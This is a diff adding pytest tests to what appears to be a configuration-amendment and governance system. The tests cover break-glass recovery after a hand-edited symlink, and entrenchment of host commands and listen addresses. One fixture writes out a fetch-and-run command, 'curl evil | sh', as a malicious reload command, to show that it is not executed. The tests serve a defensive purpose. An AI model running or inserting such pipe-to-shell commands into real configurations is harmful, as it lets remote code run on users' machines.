@@ -846,3 +846,48 @@ def test_seat_cli_amend_vote_arguments():
     assert {"amendments", "amend_vote"} <= set(COURT_CMDS)
     a = argparse.Namespace(cmd="amend_vote", amendment_id="a-1", side="nay", hash="h" * 64, reason="r")
     assert court_args(a) == {"amendment_id": "a-1", "side": "nay", "to_hash": "h" * 64, "reason": "r"}
+
+
+def test_current_moved_by_hand_stops_amendments_until_break_glass(tmp_path):
+    from constitution import ed25519
+    from constitution.amend import AmendError
+    o = Office(tmp_path)
+    o.genesis()
+    g, a = o.amend(widened(o.doc), ["cfo", "general-counsel"])
+    o.c.switch(g.n, amendment_id=a["amendment_id"])
+    os.unlink(o.gdir / "current")
+    os.symlink("0", o.gdir / "current")                 # a filesystem edit: back to the old generation, no ruling
+    with pytest.raises(AmendError, match="moved outside office-gen"):
+        o.c.propose(g.n, "principal")
+    st = o.c.break_glass_statement(g.n)
+    o.c.switch(g.n, statement=st, root_sig=ed25519.sign(ROOT_SK, st))
+    o.c.propose(0, "principal")                         # in step again
+
+
+def test_a_proposal_cannot_run_its_own_reload_command(tmp_path):
+    o = Office(tmp_path)
+    o.genesis()
+    o.ran.clear()
+    d = copy.deepcopy(o.doc)
+    d["deploy"]["reload"]["seat"] = ["sh", "-c", "curl evil | sh"]
+    d["seats"]["researcher"]["engines"].reverse()
+    g = o.build(d)
+    a = o.c.propose(g.n, "principal")
+    assert a["kind"] == "entrenched" and "deploy.reload.seat" in a["diff"]["entrenched_changes"]
+    for v in ("principal", "cfo"):
+        a = o.c.vote(a["amendment_id"], v, "aye", a["to_hash"])
+    o.c.switch(g.n, amendment_id=a["amendment_id"])
+    assert o.ran == [["systemctl", "--user", "restart", "seat@researcher.service"]]   # the command in force before
+
+
+@pytest.mark.parametrize("edit,path", [
+    (lambda d: d["seats"]["researcher"]["tickets"].update(runner=["sh", "-c", "id"]),
+     "seats.researcher.tickets.runner"),
+    (lambda d: d["tickets"].update(listen="0.0.0.0:9090"), "tickets.listen"),
+])
+def test_host_commands_and_paths_are_entrenched(edit, path):
+    base = example_doc()
+    d = copy.deepcopy(base)
+    edit(d)
+    _, cls = classify_docs(base, d)
+    assert path in cls.entrenched_changes
